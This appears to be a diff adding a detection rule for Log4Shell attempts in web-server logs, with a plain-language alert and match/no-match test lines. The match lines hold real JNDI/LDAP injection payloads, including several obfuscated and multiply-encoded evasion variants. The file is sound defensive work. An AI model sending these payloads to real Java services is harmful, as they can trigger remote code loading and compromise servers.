@@ -1,0 +1,30 @@
+{
+  "plain": {
+    "headline": "Someone sent a well-known Java exploit to your site",
+    "meaning": "Requests carried the strings of the Log4Shell attack. It cannot work against a Node.js app, but it can against Java software that logs what visitors send.",
+    "next": "No action is needed if nothing behind your site runs Java. If something does, make sure its Log4j is version 2.17.1 or later."
+  },
+  "tests": {
+    "source": "webserver",
+    "placeholders": {},
+    "match": [
+      "203.0.113.50 - - [05/Dec/2026:10:00:00 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"${jndi:ldap://203.0.113.50:1389/a}\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:05 +0000] \"GET /search?q=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.50%2Fa%7D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:10 +0000] \"GET / HTTP/1.1\" 200 512 \"${${lower:j}ndi:ldap://203.0.113.50/a}\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:15 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"${j${::-n}di:ldap://203.0.113.50/a}\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:20 +0000] \"GET /search?q=$%7Bjndi%3Aldap%3A//203.0.113.50/a%7D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:25 +0000] \"GET /search?q=%2524%257Bjndi%253Aldap%253A%252F%252F203.0.113.50%252Fa%257D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "203.0.113.50 - - [05/Dec/2026:10:00:30 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"${base64:JHtqbmRpOmxkYXA6Ly94L2F9}\"",
+      "203.0.113.50 - - [05/Dec/2026:11:50:00 +0000] \"GET /?q=%24%7Bjndi%3Aldap%3A%2F%2F203%2E0%2E113%2E50%3A1389%2Fa%7D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\"",
+      "203.0.113.50 - - [05/Dec/2026:11:51:00 +0000] \"GET /?q=%2524%257Bjndi%253Aldap%253A%252F%252F203%252E0%252E113%252E50%253A1389%252Fa%257D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\"",
+      "203.0.113.50 - - [05/Dec/2026:11:52:00 +0000] \"GET /?q=%c0%a4%c1%bbjndi%c0%baldap%c0%ba%c0%af%c0%af203%c0%ae0%c0%ae113%c0%ae50%c0%ba1389%c0%afa%c1%bd HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+    ],
+    "no_match": [
+      "198.51.100.7 - - [05/Dec/2026:10:00:00 +0000] \"GET /search?q=java+logging HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "198.51.100.7 - - [05/Dec/2026:10:00:05 +0000] \"GET /pricing?plan=pro&price=%2410 HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "198.51.100.7 - - [05/Dec/2026:10:00:10 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Firefox/133.0\"",
+      "198.51.100.7 - - [05/Dec/2026:10:00:15 +0000] \"GET /docs/templates?q=%24%7Bname%7D HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)\"",
+      "203.0.113.50 - - [05/Dec/2026:11:53:00 +0000] \"GET /?q=jndi+tutorial HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0\""
+    ]
+  }
+}
